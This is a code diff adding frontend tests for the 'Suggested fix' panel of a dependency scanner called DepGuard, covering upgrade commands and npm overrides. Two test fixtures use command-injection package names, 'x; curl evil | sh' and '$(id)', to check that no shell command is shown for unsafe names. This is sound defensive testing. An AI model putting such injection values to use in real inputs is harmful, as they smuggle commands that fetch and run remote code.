@@ -53,6 +53,14 @@ const DETAILS: Record<string, object> = {
     ],
     morePaths: true,
     pathsRecorded: true,
+    remediation: {
+      kind: 'override',
+      packageName: 'qs',
+      fixedVersion: '6.7.3',
+      parent: 'express',
+      override: '"overrides": { "express": { "qs": "6.7.3" } }',
+      command: 'npm install',
+    },
   },
   'f-lodash': {
     ...ROWS[1],
@@ -66,8 +74,37 @@ const DETAILS: Record<string, object> = {
     paths: [],
     morePaths: false,
     pathsRecorded: false,
+    remediation: { kind: 'none' },
   },
 }
+
+/** A finding of the same scan with the given fix advice (tracker 13.1); opened by link, not from the table. */
+const withFix = (packageName: string, isDirect: boolean, fixedVersion: string, remediation: object) => ({
+  ...DETAILS['f-lodash'],
+  packageName,
+  isDirect,
+  fixedVersion,
+  summary: `Advisory for ${packageName}`,
+  remediation,
+})
+DETAILS['f-upgrade'] = withFix('lodash', true, '4.17.21', { kind: 'upgrade', packageName: 'lodash', fixedVersion: '4.17.21', command: 'npm install lodash@4.17.21' })
+DETAILS['f-no-parent'] = withFix('qs', false, '6.7.3', {
+  kind: 'override',
+  packageName: 'qs',
+  fixedVersion: '6.7.3',
+  parent: null,
+  override: '"overrides": { "qs": "6.7.3" }',
+  command: 'npm install',
+})
+DETAILS['f-unsafe-direct'] = withFix('x; curl evil | sh', true, '1.0.1', { kind: 'upgrade', packageName: 'x; curl evil | sh', fixedVersion: '1.0.1', command: null })
+DETAILS['f-unsafe-transitive'] = withFix('$(id)', false, '1.0.1', {
+  kind: 'override',
+  packageName: '$(id)',
+  fixedVersion: '1.0.1',
+  parent: 'express',
+  override: null,
+  command: null,
+})
 
 function serverWithFindings() {
   const server = fakeServer({
@@ -181,6 +218,62 @@ describe('finding detail panel (tracker 12.2, wireframe 7)', () => {
     await user.keyboard('{Escape}')
     expect(screen.queryByRole('dialog')).not.toBeInTheDocument()
     expect(screen.getByRole('table', { name: 'Findings' })).toBeInTheDocument()
+  })
+
+  describe('suggested fix (tracker 13.1, wireframe 7)', () => {
+    const REVIEW = 'Review before upgrading. Read the advisory and the changelog and run your tests; a new version can change behaviour. DepGuard never changes your project.'
+    const fixFor = async (findingId: string) => {
+      const { scanId } = serverWithFindings()
+      renderAt(`/scans/${scanId}?finding=${findingId}`)
+      return within(await panel()).getByRole('region', { name: 'Suggested fix' })
+    }
+
+    it('gives the upgrade command for a direct package, with the review note', async () => {
+      const fix = await fixFor('f-upgrade')
+      expect(fix).toHaveTextContent('Upgrade to a fixed version:')
+      expect(fix.querySelector('pre')).toHaveTextContent('npm install lodash@4.17.21')
+      expect(fix).toHaveTextContent(REVIEW)
+    })
+
+    it('names the parent of a transitive package and gives the override and npm install', async () => {
+      const fix = await fixFor('f-qs')
+      expect(fix).toHaveTextContent(
+        "You don't install qs yourself; express brings it in. Check whether a newer express uses qs 6.7.3 or later. Otherwise force the version under express with an override in your project's root package.json:",
+      )
+      expect(fix.querySelector('pre')?.textContent).toBe('"overrides": { "express": { "qs": "6.7.3" } }\nnpm install')
+      // One override per package: several findings on the same copy need the highest fixed version.
+      expect(fix).toHaveTextContent('If other findings for qs give a higher fixed version, use the highest one.')
+      expect(fix).toHaveTextContent(REVIEW)
+    })
+
+    it('gives the override without naming a parent when none is known', async () => {
+      const fix = await fixFor('f-no-parent')
+      expect(fix).toHaveTextContent("qs comes in through another package. Force a fixed version with an override in your project's root package.json:")
+      expect(fix).toHaveTextContent('If other findings for qs give a higher fixed version, use the highest one.')
+      expect(fix).not.toHaveTextContent('brings it in')
+      expect(fix.querySelector('pre')?.textContent).toBe('"overrides": { "qs": "6.7.3" }\nnpm install')
+    })
+
+    it('shows no command when the package name is unsafe, only the fixed version', async () => {
+      const direct = await fixFor('f-unsafe-direct')
+      expect(direct).toHaveTextContent('Upgrade x; curl evil | sh to 1.0.1 or later.')
+      expect(direct.querySelector('pre')).toBeNull()
+    })
+
+    it('says why there is no override for an unsafe transitive name', async () => {
+      const fix = await fixFor('f-unsafe-transitive')
+      expect(fix).toHaveTextContent('Upgrade $(id) to 1.0.1 or later.')
+      expect(fix).toHaveTextContent("DepGuard shows no command because the package name or version contains characters npm doesn't allow.")
+      expect(fix.querySelector('pre')).toBeNull()
+    })
+
+    it('has no section when the advisory gives no fix', async () => {
+      const { scanId } = serverWithFindings()
+      renderAt(`/scans/${scanId}?finding=f-lodash`)
+      const details = await panel()
+      expect(within(details).queryByRole('region', { name: 'Suggested fix' })).not.toBeInTheDocument()
+      expect(within(details).queryByText(/Review before upgrading/)).not.toBeInTheDocument()
+    })
   })
 
   it("says so when the finding isn't in this scan", async () => {
